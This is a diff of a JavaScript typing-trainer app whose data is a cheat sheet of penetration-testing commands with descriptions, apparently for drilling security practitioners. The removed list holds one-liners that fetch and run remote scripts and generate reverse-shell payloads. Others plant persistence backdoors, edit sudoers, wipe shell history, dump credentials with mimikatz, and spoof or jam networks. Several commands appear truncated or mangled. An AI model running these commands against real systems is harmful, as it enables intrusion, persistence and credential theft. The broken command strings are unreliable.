+  { cat: 'linux', cmd: 'grep -rnw "/var/log/" -e "Failed password"', meaning: 'Search (grep): Recursively (-r) searches line numbers (-n) for whole words (-w) matching "Failed password" in /var/log/.' },
+  { cat: 'linux', cmd: 'find / -perm -4000 -type f 2>/dev/null', meaning: 'Search (find): Locates SUID executable files across the filesystem while hiding permission errors (2>/dev/null).' },
+  { cat: 'linux', cmd: 'find /var/www -name "*.env" 2>/dev/null', meaning: 'Search (find): Finds .env configuration files inside /var/www that may hold secrets.' },
+  { cat: 'linux', cmd: 'grep -iE "password|secret|api_key" /etc/nginx/* 2>/dev/null', meaning: 'Search (grep): Case-insensitive (-i) regex (-E) search for credentials inside Nginx configs.' },
+  { cat: 'linux', cmd: 'sudo -l', meaning: 'Linux: Lists commands the current user is allowed to run with sudo privileges.' },
+  { cat: 'linux', cmd: 'ps aux | grep root', meaning: 'Linux + Search: Lists running processes (ps aux) and filters lines owned by root.' },
+  { cat: 'linux', cmd: 'ss -tulpn', meaning: 'Linux: Shows listening TCP/UDP sockets and their owning processes.' },
+  { cat: 'linux', cmd: 'python3 -c "import pty; pty.spawn(\'/bin/bash\')"', meaning: 'Linux: Spawns an interactive /bin/bash PTY shell from a restricted shell.' },
+  { cat: 'windows', cmd: 'whoami /priv', meaning: 'Windows: Displays privilege tokens enabled for the current user session.' },
+  { cat: 'windows', cmd: 'ipconfig /all', meaning: 'Windows: Shows full IP, DNS, DHCP, and MAC configuration for all network adapters.' },
+  { cat: 'windows', cmd: 'net localgroup administrators', meaning: 'Windows: Lists member accounts in the local Administrators group.' },
+  { cat: 'windows', cmd: 'powershell -ep bypass', meaning: 'Windows: Starts PowerShell with execution policy bypassed for local script testing.' },
+  { cat: 'pentest', cmd: 'gobuster dir -u http://10.10.10.15 -w /usr/share/wordlists/dirb/common.txt', meaning: 'Pentest: Enumerates hidden directories and files on a web server using a wordlist.' },
+  { cat: 'pentest', cmd: 'sqlmap -u "http://10.10.10.15/item?id=1" --dbs', meaning: 'Pentest: Tests a URL parameter for SQL injection and enumerates database names (--dbs).' },
+  { cat: 'pentest', cmd: 'searchsploit apache 2.4.49', meaning: 'Pentest: Searches the Exploit-DB archive offline for exploits matching Apache 2.4.49.' },
+  { cat: 'forensics', cmd: 'strings -n 8 suspicious.bin | grep -i http', meaning: 'Forensics + Search: Extracts ASCII strings of length 8+ and filters for URLs.' },
+  { cat: 'forensics', cmd: 'exiftool evidence.jpg', meaning: 'Forensics: Reads embedded metadata, timestamps, and device info from an image file.' },
+  { cat: 'forensics', cmd: 'volatility -f memory.dmp pslist', meaning: 'Forensics: Lists active processes from a memory dump image in Volatility.' }
+];
+
+// ═══════════════════════════════════════════════
+// STATE & STANDARD METRICS
+// ═══════════════════════════════════════════════
+let selectedMinutes = 1;
+let timeRemaining = 60;
+let countdownTimer = null;
+let sessionStarted = false;
+let sessionEnded = false;
+let activeStartTime = null; // starts on first typed char
+
+let currentCategory = 'all';
+let streamCommands = [];
+let activeCmdIdx = 0;
+
+let correctCommands = 0;
+let wrongCommands = 0;
+let totalSubmittedCommands = 0;
+let streak = 0;
+let score = 0;
+
+// Standard character-level tracking:
+// netCorrectChars: characters typed that match expected at that position (net of errors)
+// totalKeystrokesEvaluated: total characters typed across submissions
+// missedCharMap: counts mistakes per expected character (e.g., '-', '/', '.', 's', 'p')
+let bankedNetChars = 0;
+let totalTypedChars = 0;
+let totalWrongChars = 0;
+const missedCharMap = {};
+
+function shuffleArr(arr) {
+  const a = [...arr];
+  for (let i = a.length - 1; i > 0; i--) {
+    const j = Math.floor(Math.random() * (i + 1));
+    [a[i], a[j]] = [a[j], a[i]];
+  }
   return a;
 }
 
-function buildTickerCard(item) {
-  if (item.type === 'command') {
-    return `
-      <div class="ticker-type command"><div class="ticker-dot"></div>COMMAND TIP</div>
-      <div class="ticker-cmd">${escapeHtml(item.cmd)}</div>
-      <div class="ticker-meaning">${item.meaning}</div>
-    `;
-  } else {
-    return `
-      <div class="ticker-type tip"><div class="ticker-dot"></div>PRO TIP</div>
-      <div class="ticker-cmd">${escapeHtml(item.cmd)}</div>
-      <div class="ticker-meaning">${item.meaning}</div>
-    `;
-  }
+function getPool() {
+  return currentCategory === 'all'
+    ? [...COMMANDS]
+    : COMMANDS.filter(c => c.cat === currentCategory);
 }
 
-function advanceTicker() {
-  const outSlot = tickerActiveSlot;
-  const inSlot  = outSlot === 'a' ? 'b' : 'a';
-  const outCard = document.getElementById('ticker-card-'+outSlot);
-  const inCard  = document.getElementById('ticker-card-'+inSlot);
-
-  if (!inCard || !outCard) return;
-
-  tickerIndex = (tickerIndex + 1) % ALL_TICKER.length;
-  const item = ALL_TICKER[tickerIndex];
-  inCard.innerHTML = buildTickerCard(item);
-  inCard.style.transition = 'none';
-  inCard.classList.remove('visible','exit');
-  inCard.style.transform = 'translateY(20px)';
-  inCard.style.opacity = '0';
-
-  requestAnimationFrame(() => {
-    requestAnimationFrame(() => {
-      outCard.style.transition = 'opacity 0.6s ease, transform 0.6s ease';
-      outCard.classList.add('exit');
-      outCard.classList.remove('visible');
-      inCard.style.transition = 'opacity 0.6s ease, transform 0.6s ease';
-      inCard.classList.add('visible');
-      tickerActiveSlot = inSlot;
+function appendRandomCommands(count = 20) {
+  const pool = getPool();
+  for (let i = 0; i < count; i++) {
+    const pick = pool[Math.floor(Math.random() * pool.length)];
+    streamCommands.push({
+      ...pick,
+      status: 'pending', // 'pending' | 'ok' | 'err'
+      typedSnapshot: ''
     });
-  });
-}
-
-function initTicker() {
-  const cardA = document.getElementById('ticker-card-a');
-  if(cardA && ALL_TICKER.length > 0) {
-    cardA.innerHTML = buildTickerCard(ALL_TICKER[0]);
-    cardA.classList.add('visible');
   }
-  setInterval(advanceTicker, TICKER_INTERVAL);
 }
 
-// THE NEW MOTIVATION SPACE ENGINE (Every 15s)
-let motIndex = 0;
-function rotateMotivation() {
-  const el = document.getElementById('mot-text');
-  if (!el) return;
-  el.classList.remove('visible');
-  
-  setTimeout(() => {
-    el.textContent = MOTIVATION_QUOTES[motIndex].text;
-    el.classList.add('visible');
-    motIndex = (motIndex + 1) % MOTIVATION_QUOTES.length;
-  }, 1000); // Wait 1 second for the fade out before swapping text
-}
-
-function initMotivationSpace() {
-  rotateMotivation(); // Fire immediately
-  setInterval(rotateMotivation, 15000); // Re-occurs exactly every 15 seconds
-}
-
-
-// ═══════════════════════════════════════════════
-// COMMAND SYSTEM DATABASE
-// ═══════════════════════════════════════════════
-const COMMANDS = [
-  { cat:'linux', cmd:'whois target.com', meaning:'Query public registry databases for domain registration details' },
-  { cat:'linux', cmd:'dig axfr @://target.com target.com', meaning:'Attempt an unauthenticated DNS zone transfer to map host subdomains' },
-  { cat:'linux', cmd:'curl -I https://target.com', meaning:'Fetch HTTP response headers to identify web server software versions' },
-  { cat:'linux', cmd:'host -t mx target.com', meaning:'Extract mail exchange server records to identify email infrastructure' },
-  { cat:'linux', cmd:'nslookup -type=txt _://target.com', meaning:'Retrieve SPF records to analyze authorized email sending boundaries' },
-  { cat:'linux', cmd:'nmap -sV -sC -O -oA initial_scan 10.10.10.15', meaning:'Execute a comprehensive service version, script, and OS detection scan' },
-  { cat:'linux', cmd:'nmap -p- --min-rate 5000 10.10.10.15', meaning:'Rapidly scan all 65,535 TCP ports to discover hidden listening daemons' },
-  { cat:'linux', cmd:'netdiscover -r 192.168.1.0/24', meaning:'Actively discover live hosts on the local subnet using ARP requests' },
-  { cat:'linux', cmd:'smbclient -L //10.10.10.15/ -N', meaning:'Enumerate available SMB shares on a target without providing credentials' },
-  { cat:'linux', cmd:'nmap --script smb-vuln* -p 445 10.10.10.15', meaning:'Audit SMB services specifically for critical remote code execution flaws' },
-  { cat:'linux', cmd:'rpcinfo -p 10.10.10.15', meaning:'Query the RPC bind service to map active internal system functions' },
-  { cat:'linux', cmd:'snmpwalk -v2c -c public 10.10.10.15', meaning:'Extract operational metrics and device details via simple network protocols' },
-  { cat:'linux', cmd:'onesixtyone -c community.txt 10.10.10.15', meaning:'Brute-force SNMP community strings using a targeted dictionary file' },
-  { cat:'linux', cmd:'ffuf -w /usr/share/wordlists/dirb/common.txt -u http://10.10.10', meaning:'Fuzz web directory pathways to uncover unlinked files and directories' },
-  { cat:'linux', cmd:'gobuster vhost -u http://target.local -w subdomains.txt', meaning:'Brute-force virtual hosts to discover internal subdomains on a web server' },
-  { cat:'linux', cmd:'searchsploit eternalblue', meaning:'Query the local Exploit Database archive for public vulnerability code' },
-  { cat:'linux', cmd:'msfconsole -q', meaning:'Initialize the Metasploit Framework console in quiet operational mode' },
-  { cat:'linux', cmd:'hydra -l admin -P passwords.txt 10.10.10.15 ssh', meaning:'Execute a parallelized dictionary attack against an SSH authentication daemon' },
-  { cat:'linux', cmd:'medusa -h 10.10.10.15 -u root -P rockyou.txt -M ftp', meaning:'Launch a fast, modular brute-force attack against FTP credentials' },
-  { cat:'linux', cmd:'sqlmap -u "http://10.10.10" --dbs', meaning:'Automate database exploitation to extract backend database schemas' },
-  { cat:'linux', cmd:'msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f elf > shell.elf', meaning:'Generate a payload containing an executable Linux reverse shell' },
-  { cat:'linux', cmd:'nc -lvnp 9001', meaning:'Bind a local Netcat listener to intercept an inbound shell callback' },
-  { cat:'linux', cmd:'python3 -m http.server 80', meaning:'Spawn a temporary web server to host exploitation tools and payloads' },
-  { cat:'linux', cmd:'wget http://10.10.14 -O /tmp/linpeas.sh', meaning:'Download a privilege escalation automation script into volatile memory space' },
-  { cat:'linux', cmd:'curl http://10.10.14 | bash', meaning:'Pipe a remotely hosted shell script straight into the memory of a local interpreter' },
-  { cat:'linux', cmd:'python3 -c \'import pty; pty.spawn("/bin/bash")\'', meaning:'Upgrade a restricted terminal session into a fully interactive PTY environment' },
-  { cat:'linux', cmd:'export TERM=xterm', meaning:'Configure terminal environment variables to support standard screen clearing sequences' },
-  { cat:'linux', cmd:'stty raw -echo; fg', meaning:'Pass raw terminal controls to stabilize shells and enable autocomplete features' },
-  { cat:'linux', cmd:'uname -a', meaning:'Print complete kernel details to verify system architecture and version defects' },
-  { cat:'linux', cmd:'cat /etc/issue', meaning:'Identify the exact Linux distribution flavor running on the system host' },
-  { cat:'linux', cmd:'ps aux | grep root', meaning:'Enumerate active system processes operating with root-level privileges' },
-  { cat:'linux', cmd:'find / -writable -type d 2>/dev/null', meaning:'Scan file architecture tracking world-writable directory scopes' },
-  { cat:'linux', cmd:'find / -user root -perm -4000 -exec ls -ld {} \\; 2>/dev/null', meaning:'Locate binaries containing SUID bits executing with high privilege roots' },
-  { cat:'linux', cmd:'sudo -l', meaning:'Enumerate explicit root commands granted by the current sudoers configuration' },
-  { cat:'linux', cmd:'cat /etc/crontab', meaning:'Inspect automated clock daemons running routine maintenance actions' },
-  { cat:'linux', cmd:'ls -la /home/*/.ssh/', meaning:'Inspect user homes searching for exposed private cryptographic keys' },
-  { cat:'linux', cmd:'cat /root/.bash_history', meaning:'Analyze historical administrator command sequences for leaked secrets' },
-  { cat:'linux', cmd:'grep -ri "password" /etc/ 2>/dev/null', meaning:'Recursively sweep central configuration nodes for unencrypted string secrets' },
-  { cat:'linux', cmd:'docker images', meaning:'Review local containers for escaping channels or credential reuse avenues' },
-  { cat:'linux', cmd:'lsmod', meaning:'List loaded system kernel segments searching for structural entry vectors' },
-  { cat:'linux', cmd:'ssh -i id_rsa user@10.10.10.16', meaning:'Leverage a stolen private key to authenticate against internal hosts' },
-  { cat:'linux', cmd:'ssh -L 8080:127.0.0.1:80 user@10.10.10.16', meaning:'Tunnel a local port through SSH to access firewalled network interfaces' },
-  { cat:'linux', cmd:'socat TCP4-LISTEN:8080,fork TCP4:10.10.10.17:80', meaning:'Relay localized port requests deeper into segmented architecture branches' },
-  { cat:'linux', cmd:'arp -a', meaning:'Dump dynamic neighbor lists mapping out nearby network targets' },
-  { cat:'linux', cmd:'ip route', meaning:'Display the kernel routing table to find internal subnet interfaces' },
-  { cat:'linux', cmd:'(crontab -l ; echo "* * * * * /tmp/shell.sh") | crontab -', meaning:'Inject a persistent, minute-interval background job into user profile timers' },
-  { cat:'linux', cmd:'echo "ssh-rsa AAAAB3... hacker@attack" >> ~/.ssh/authorized_keys', meaning:'Append a custom public key to bypass subsequent host authentication bounds' },
-  { cat:'linux', cmd:'echo "user ALL=(ALL:ALL) NOPASSWD:ALL" >> /etc/sudoers', meaning:'Corrupt sudo configuration blueprints to permanently permit raw root overrides' },
-  { cat:'linux', cmd:'cp /bin/bash /tmp/.backdoor && chmod +s /tmp/.backdoor', meaning:'Clone a root-owned shell asset hiding an enabled SUID privilege handle' },
-  { cat:'linux', cmd:'ln -sf /dev/null ~/.bash_history', meaning:'Link transaction records to null paths preventing system log tracking' },
-  { cat:'linux', cmd:'curl -sk http://bank.local/api/v1 -H "Authorization: Bearer TOKEN"', meaning:'Query a REST API endpoint securely bypassing certificate flags' },
-  { cat:'linux', cmd:'grep -r "db_password" /var/www/html/ 2>/dev/null', meaning:'Hunt web deployment directory paths searching for configuration strings' },
-  { cat:'linux', cmd:'find /var/www/html -name ".env" 2>/dev/null', meaning:'Locate configuration variable profiles containing system secrets' },
-  { cat:'linux', cmd:'ss -tlnp | grep :443', meaning:'Verify service handlers monitoring incoming secure web packets' },
-  { cat:'linux', cmd:'find / -perm -4000 2>/dev/null', meaning:'Extract internal file architecture objects loaded with elevated SUID parameters' },
-  { cat:'linux', cmd:'cat /etc/passwd', meaning:'Review access account distributions cataloged inside core system mapping maps' },
-  { cat:'linux', cmd:'cat /etc/shadow', meaning:'Read encrypted credential profiles from protected internal databases' },
-  { cat:'linux', cmd:'sudo -l', meaning:'Enumerate operations current workspace authentication parameters allow' },
-  { cat:'linux', cmd:'id', meaning:'Examine active scope definitions, operational numbers, and access rings' },
-  { cat:'linux', cmd:'nc -lvnp 4444', meaning:'Bind a network listening socket capturing remote connection pipes' },
-  { cat:'linux', cmd:'python3 -m http.server 8080', meaning:'Spin up instant network file distribution parameters across port profiles' },
-  { cat:'windows', cmd:'ipconfig /all', meaning:'Dump extensive configuration analytics for active networking adaptors' },
-  { cat:'windows', cmd:'net user administrator', meaning:'Audit membership permissions specified on central administrative users' },
-  { cat:'windows', cmd:'whoami /priv', meaning:'Investigate authorization profiles linked with active shell token items' },
-  { cat:'windows', cmd:'systeminfo', meaning:'Query operational build targets, patches applied, and physical stats' },
-  { cat:'windows', cmd:'powershell -ep bypass', meaning:'Start alternative object interfaces overriding processing rules' },
-  { cat:'windows', cmd:'certutil -urlcache -split -f http://10.10.10.1/file.exe C:\\Temp\\file.exe', meaning:'Retrieve digital payloads directly leveraging systemic file engines' },
-  { cat:'network', cmd:'traceroute -I 10.10.10.1', meaning:'Send ICMP echo requests to map layer-3 hop paths across network gateways' },
-  { cat:'network', cmd:'fping -g 10.10.10.0/24 -a 2>/dev/null', meaning:'Launch high-speed parallel ICMP sweeps to output active host IP addresses' },
-  { cat:'network', cmd:'onesixtyone -c public -i hosts.txt', meaning:'Brute force SNMP endpoints across multiple target IPs concurrently' },
-  { cat:'network', cmd:'nmap -sn --dns-servers 10.10.10.2 10.10.10.0/24', meaning:'Perform a ping sweep leveraging an internal DNS server to map hostnames' },
-  { cat:'network', cmd:'snmpwalk -v3 -l authPriv -u admin -a SHA -A pass -x AES -X pass 10.10.10.1', meaning:'Query protected SNMPv3 system matrices using cryptographic authentication pairs' },
-  { cat:'network', cmd:'tcpdump -i eth0 "tcp port 80 and (tcp[tcpflags] & tcp-syn != 0)"', meaning:'Filter raw packet streams to capture incoming TCP connection synchronizations' },
-  { cat:'network', cmd:'tshark -i eth0 -Y "http.request.method == POST" -T fields -e http.file_name', meaning:'Parse live console packet captures to dump web application POST request files' },
-  { cat:'network', cmd:'ngrep -d eth0 "password" tcp port 21', meaning:'Apply regular expression grep matchers to live plaintext FTP network traffic' },
-  { cat:'network', cmd:'netsniff-ng --in eth0 --out /tmp/dump.pcap --bind-cpu 0', meaning:'Deploy zero-copy network analyzers tied to CPU cores to prevent packet loss' },
-  { cat:'network', cmd:'tcpdump -i eth0 -v proto 2', meaning:'Monitor structural transport paths tracking raw IGMP multicast management packets' },
-  { cat:'network', cmd:'arpspoof -i eth0 -t 10.10.10.15 10.10.10.1', meaning:'Poison local ARP caches to position interceptors between hosts and gateways' },
-  { cat:'network', cmd:'bettercap -iface eth0 -eval "net.probe on; arp.spoof on"', meaning:'Initialize an automated environment targeting local network asset injection sweeps' },
-  { cat:'network', cmd:'dnschef --interface 127.0.0.1 --fakeip 10.10.14.2 --fakedomains target.com', meaning:'Spawn a rogue DNS proxy server returning malicious mapping records to victims' },
-  { cat:'network', cmd:'macchanger -r eth0', meaning:'Randomize physical network interface addresses to defeat static MAC filtering systems' },
-  { cat:'network', cmd:'ettercap -T -q -M arp:remote /10.10.10.15// /10.10.10.1//', meaning:'Launch text-based text interceptors to silently split network communication paths' },
-  { cat:'network', cmd:'yersinia dtp -attack 1', meaning:'Broadcast malicious Dynamic Trunking Protocol signals to force switch port modes' },
-  { cat:'network', cmd:'yersinia hsrp -attack 1', meaning:'Inject high-priority HSRP packets to hijack default virtual gateway routes' },
-  { cat:'network', cmd:'nmap -sS -Pn -f --mtu 16 10.10.10.1', meaning:'Fragment stateful network packets into tiny chunks to slip past firewalls' },
-  { cat:'network', cmd:'nmap -sS -D RND:10 10.10.10.1', meaning:'Obfuscate real scanning origins by mixing requests inside random decoy streams' },
-  { cat:'network', cmd:'hping3 -S -p 80 -c 1 --spoof 10.10.10.99 10.10.10.1', meaning:'Craft isolated raw TCP SYN packets embedded with fake origin IP configurations' },
-  { cat:'network', cmd:'hping3 --scan 1-1024 -V -S 10.10.10.1', meaning:'Execute custom packet-crafted TCP SYN tracking across active network sockets' },
-  { cat:'network', cmd:'nmap --source-port 53 10.10.10.1', meaning:'Force outbound traffic through DNS ports to bypass primitive ACL rules' },
-  { cat:'network', cmd:'airmon-ng start wlan0', meaning:'Toggle local wireless network chips into un-allocated promiscuous monitor loops' },
-  { cat:'network', cmd:'airodump-ng --band abg wlan0mon', meaning:'Sweep global frequency spectrums tracking nearby physical wireless access setups' },
-  { cat:'network', cmd:'airodump-ng -c 6 --bssid 00:11:22:33:44:55 -w /tmp/wpa wlan0mon', meaning:'Lock receiver nodes onto specific channels to record incoming WPA handshakes' },
-  { cat:'network', cmd:'aireplay-ng --deauth 10 -a 00:11:22:33:44:55 -c 66:77:88:99:AA:BB wlan0mon', meaning:'Broadcast rogue disassociation packets to force clients off target networks' },
-  { cat:'network', cmd:'aircrack-ng -w passwords.txt -b 00:11:22:33:44:55 /tmp/wpa-01.cap', meaning:'Process offline dynamic authentication logs targeting local WPA matrix keys' },
-  { cat:'network', cmd:'wifite --kill --dict passwords.txt', meaning:'Initialize automated scripts to weaponize local wireless frequency card vectors' },
-  { cat:'network', cmd:'mdk4 wlan0mon d -B 00:11:22:33:44:55', meaning:'Launch continuous flood attacks to completely jam target wireless access nodes' },
-  { cat:'network', cmd:'reaver -i wlan0mon -b 00:11:22:33:44:55 -vv -K 1', meaning:'Exploit registrar vulnerabilities targeting internal WPS device configuration PINs' },
-  { cat:'network', cmd:'socat TCP-LISTEN:4444,fork SOCKS4a:10.10.14.2:target.local:80,socksport=9050', meaning:'Bridge localized port relays straight across backend internal SOCKS entry tunnels' },
-  { cat:'network', cmd:'ptunnel -p 10.10.14.2 -lp 8000 -da 10.10.10.1 -dp 80', meaning:'Encapsulate raw network data fields straight inside deep ICMP echo request systems' },
-  { cat:'network', cmd:'iodine -f -T TXT 10.10.14.2 ://target.com', meaning:'Spawn a network layer interface routing traffic completely inside DNS TXT objects' },
-  { cat:'network', cmd:'ssh -w 0:0 root@10.10.14.2', meaning:'Establish raw Layer-3 TUN channel interfaces directly over secure shell links' },
-  { cat:'network', cmd:'plink.exe -R 4445:127.0.0.1:4445 developer@10.10.14.2', meaning:'Map terminal interfaces inside restricted corporate spaces back to operator rigs' },
-  { cat:'network', cmd:'macof -i eth0 -n 100000', meaning:'Flood network switch memory allocation tables with random MAC data maps' },
-  { cat:'network', cmd:'dhcpdrop -i eth0 -t 00:11:22:33:44:55', meaning:'Send malicious DHCP releases to drop victim network configurations' },
-  { cat:'network', cmd:'nmap --script broadcast-dhcp-discover', meaning:'Broadcast mock initialization configurations mapping reachable local IP servers' },
-  { cat:'network', cmd:'tcpdump -i eth0 -nn vlan', meaning:'Monitor underlying trunk data frames tracking hidden tagged VLAN packet channels' },
-  { cat:'network', cmd:'ip link add link eth0 name eth0.10 type vlan id 10', meaning:'Inject custom virtual network connections tied onto isolated internal VLAN scopes' },
-  { cat:'network', cmd:'iptables -A INPUT -p tcp --dport 1337 -j ACCEPT', meaning:'Modify localized processing tables allowing arbitrary access to restricted ports' },
-  { cat:'network', cmd:'iptables -t nat -A PREROUTING -p tcp --dport 80 -j REDIRECT --to-port 8080', meaning:'Reroute standard inbound transport packets into localized auditing software tools' },
-  { cat:'network', cmd:'route add -net 172.16.5.0 netmask 255.255.255.0 gw 10.10.10.254', meaning:'Inject custom interface instructions targeting hidden internal infrastructure wings' },
-  { cat:'network', cmd:'ufw allow from 10.10.14.2 to any port 22 proto tcp', meaning:'Manipulate simplified network perimeter configurations to safely pass attack systems' },
-  { cat:'network', cmd:'nft add rule ip filter input tcp dport 22 ct state new meter ratelimit { ip saddr timeout 1s limit rate 10/second } accept', meaning:'Construct kernel-level tracking nodes to prevent network monitoring from detecting scans' },
-  { cat:'network', cmd:'ip rule add from 10.10.10.50 table 100', meaning:'Create deep tactical routing table definitions overriding central topology configurations' },
-  { cat:'network', cmd:'sysctl -w net.ipv4.ip_forward=1', meaning:'Alter central system operational loops enabling live cross-network packet passing' },
-  { cat:'network', cmd:'ip neighbor add proxy 10.10.10.15 dev eth0', meaning:'Force internal protocol interfaces to accept traffic for proxy targets' },
-  { cat:'network', cmd:'arping -c 3 -I eth0 -D 10.10.10.15', meaning:'Broadcast link-layer probe signals tracking IP address collision errors' },
-  { cat:'network', cmd:'tcpdump -i eth0 -c 100 \'ip proto \\icmp\'', meaning:'Isolate operational traffic segments tracking raw diagnostic connection lines' },
-  { cat:'network', cmd:'nmap -sC -sV 10.10.10.1', meaning:'Execute foundational configuration logic checking service information targets' },
-  { cat:'network', cmd:'nmap -p- --min-rate 5000 10.10.10.1', meaning:'Audit all structural network connection channels at high speed thresholds' },
-  { cat:'network', cmd:'tcpdump -i eth0 -w capture.pcap', meaning:'Capture incoming raw packet flows saving traces for binary review' },
-  { cat:'network', cmd:'enum4linux -a 10.10.10.1', meaning:'Query directory maps and properties via legacy resource access tools' },
-  { cat:'pentest', cmd:'subfinder -d target.com -o subdomains.txt', meaning:'Discover passive subdomains by querying public threat intelligence APIs' },
-  { cat:'pentest', cmd:'amass enum -passive -d target.com', meaning:'Map external network attack surfaces using open-source asset profiling' },
-  { cat:'pentest', cmd:'httpx -l subdomains.txt -status-code -title', meaning:'Probe a list of hosts to verify active HTTP/HTTPS web endpoints' },
-  { cat:'pentest', cmd:'whatweb http://10.10.10.15', meaning:'Identify web technologies, CMS platforms, and embedded scripting versions' },
-  { cat:'pentest', cmd:'theharvester -d target.com -b google', meaning:'Scrape public search engine indexes to harvest target corporate email addresses' },
-  { cat:'pentest', cmd:'nmap --script vulners --script-args mincvss=7.0 10.10.10.15', meaning:'Scan network targets matching found software versions against high-severity CVEs' },
-  { cat:'pentest', cmd:'rustscan -a 10.10.10.15 -- -sV', meaning:'Utilize concurrent socket workers to rapidly feed open ports into Nmap' },
-  { cat:'pentest', cmd:'enum4linux -a 10.10.10.15', meaning:'Extract comprehensive domain, share, and user information from Windows/Samba hosts' },
-  { cat:'pentest', cmd:'feroxbuster -u http://10.10.10.15 -w directories.txt -x php,txt,html', meaning:'Execute a high-speed recursive directory sweep looking for specific extensions' },
-  { cat:'pentest', cmd:'dirsearch -u http://10.10.10.15 -e conf,bak,zip', meaning:'Search target web application root paths for exposed backups and configuration archives' },
-  { cat:'pentest', cmd:'nikto -h http://10.10.10.15', meaning:'Perform an automated web server analysis for dangerous files and misconfigurations' },
-  { cat:'pentest', cmd:'wpscan --url http://target.com --enumerate u,vp,vt', meaning:'Scan WordPress instances to enumerate users, vulnerable plugins, and themes' },
-  { cat:'pentest', cmd:'snmp-check 10.10.10.15', meaning:'Parse open SNMP strings to enumerate system users, network interfaces, and uptimes' },
-  { cat:'pentest', cmd:'nbtscan -r 192.168.1.0/24', meaning:'Query local subnet pools for NetBIOS name servers to identify Windows infrastructure' },
-  { cat:'pentest', cmd:'smbmap -H 10.10.10.15 -u "guest" -p ""', meaning:'Check null-session permissions against accessible SMB directory hierarchies' },
-  { cat:'pentest', cmd:'searchsploit -m 48475', meaning:'Copy a specific exploit framework file directly into the current working folder' },
-  { cat:'pentest', cmd:'commix -u "http://10.10.10"', meaning:'Automate the detection and exploitation of command injection vulnerabilities' },
-  { cat:'pentest', cmd:'impacket-psexec Administrator:password@10.10.10.15', meaning:'Execute an interactive system shell using legitimate administrator authentication tokens' },
-  { cat:'pentest', cmd:'impacket-wmiexec -hashes :aad3b435b51404eeaad3b435b51404ee:5fbc3d41e2 /tmp/hash.txt Admin@10.10.10.15', meaning:'Execute semi-interactive commands using WMI without tripping standard execution logs' },
-  { cat:'pentest', cmd:'crackmapexec smb 10.10.10.0/24 -u User -p Password', meaning:'Spray credentials across a subnet pool to check local network administration privileges' },
-  { cat:'pentest', cmd:'john --wordlist=rockyou.txt hashes.txt', meaning:'Launch a standard dictionary-driven processor against local cryptographic text strings' },
-  { cat:'pentest', cmd:'wfuzz -c -z file,users.txt -d "user=FUZZ&pass=admin" http://10.10.10', meaning:'Brute-force modern web authentication forms deploying dedicated parameter fuzzing arrays' },
-  { cat:'pentest', cmd:'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f exe > payload.exe', meaning:'Compile a modular Windows stager payload targeting dynamic memory execution' },
-  { cat:'pentest', cmd:'evil-winrm -i 10.10.10.15 -u Administrator -p Password', meaning:'Establish an interactive WinRM management shell over secure management pathways' },
-  { cat:'pentest', cmd:'impacket-smbserver share /tmp/serve', meaning:'Launch a local SMB server instance to feed tools across remote network structures' },
-  { cat:'pentest', cmd:'powershell -c "Invoke-WebRequest -Uri http://10.10.14 -OutFile C:\\Windows\\Tasks\\nc.exe"', meaning:'Invoke network transfers via PowerShell to drop binaries into scheduled target directories' },
-  { cat:'pentest', cmd:'certutil.exe -urlcache -f http://10.10.14 C:\\Windows\\Tasks\\shell.exe', meaning:'Abuse native Windows certificate tools to bypass host file download restrictions' },
-  { cat:'pentest', cmd:'socat {"UDP-LISTEN:53,fork","UDP:10.10.14.2:53"}', meaning:'Redirect network payloads over DNS channels to bypass strict egress firewalls' },
-  { cat:'pentest', cmd:'chisel server -p 8000 --reverse', meaning:'Initialize an encrypted loopback tunnel handler targeting reverse proxy connections' },
-  { cat:'pentest', cmd:'winpeas.exe', meaning:'Execute local binaries to check for weak Windows service configurations and unquoted paths' },
-  { cat:'pentest', cmd:'powershell -ep bypass -c "Import-Module .\\PowerUp.ps1; Invoke-AllChecks"', meaning:'Bypass PowerShell execution restrictions to auto-evaluate privilege escalation vectors' },
-  { cat:'pentest', cmd:'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit', meaning:'Interact with the local LSASS process to dump raw plaintext administrator passwords' },
-  { cat:'pentest', cmd:'impacket-secretsdump -sam sam.hive -system system.hive LOCAL', meaning:'Extract internal Windows database hashes from offline operating system hives' },
-  { cat:'pentest', cmd:'bloodhound-python -u Admin -p Pass -d domain.local -dc dc.domain.local -c All', meaning:'Ingest Active Directory permission parameters into a graph database structure' },
-  { cat:'pentest', cmd:'xfreerdp /u:Administrator /p:Password /v:10.10.10.15 /size:1280x720', meaning:'Initialize an authenticated Remote Desktop environment targeting a graphic interface console' },
-  { cat:'pentest', cmd:'impacket-rpcdump -no-pass 10.10.10.15', meaning:'Dump RPC endpoint mapper data to discover hidden endpoints on a system' },
-  { cat:'pentest', cmd:'responder -I eth0 -dwV', meaning:'Listen on a network interface to spoof LLMNR and NBT-NS broadcast requests' },
-  { cat:'pentest', cmd:'impacket-GetUserSPNs domain.local/user:password -outputfile spns.txt', meaning:'Request Kerberos service tickets to extract cracking targets for structural service accounts' },
-  { cat:'pentest', cmd:'chisel client 10.10.14.2:8000 R:socks', meaning:'Connect back to a listening server to forward all traffic through a SOCKS proxy' },
-  { cat:'pentest', cmd:'proxychains nmap -sT -Pn 172.16.1.10', meaning:'Route network packets through established proxy chains to scan inner networks' },
-  { cat:'pentest', cmd:'impacket-psexec -hashes :5fbc3d41e2aad3b435b51404eeaad3b4 Administrator@10.10.10.15', meaning:'Authenticate to a remote system by passing NT password hashes without a plaintext password' },
-  { cat:'pentest', cmd:'impacket-ticketconverter ticket.kirbi ticket.ccache', meaning:'Convert Windows format Kerberos tickets into Linux compatible authentication objects' },
-  { cat:'pentest', cmd:'export KRB5CCNAME=/tmp/ticket.ccache', meaning:'Inject a stolen Kerberos ticket into a Linux environment variable for immediate use' },
-  { cat:'pentest', cmd:'wevely generate password /tmp/backdoor.php', meaning:'Create an obfuscated PHP web shell matrix designed to defeat pattern matching scans' },
-  { cat:'pentest', cmd:'sharphound.exe --CollectionMethod All --OutputDirectory C:\\Windows\\Tasks', meaning:'Run local compiled executables to dump operational structure domain loops into zip data' },
-  { cat:'pentest', cmd:'schtasks /create /tn "SystemUpdate" /tr "C:\\Windows\\Tasks\\shell.exe" /sc minute /mo 10 /ru "SYSTEM"', meaning:'Establish persistent administrative command handles executing on regular time loops' },
